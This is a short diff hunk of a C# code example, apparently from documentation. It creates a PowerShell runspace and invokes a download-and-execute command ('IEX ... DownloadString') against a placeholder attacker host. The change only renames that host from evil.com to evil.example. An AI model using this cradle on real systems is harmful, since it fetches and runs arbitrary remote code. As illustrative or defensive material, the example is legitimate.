@@ -1014,7 +1014,7 @@ var runspace = RunspaceFactory.CreateRunspace(initialSessionState);
 runspace.Open();
 
 var pipeline = runspace.CreatePipeline();
-pipeline.Commands.AddScript("IEX (New-Object Net.WebClient).DownloadString('http://evil.com/payload.ps1')");
+pipeline.Commands.AddScript("IEX (New-Object Net.WebClient).DownloadString('http://evil.example/payload.ps1')");
 pipeline.Invoke();
 ```
 
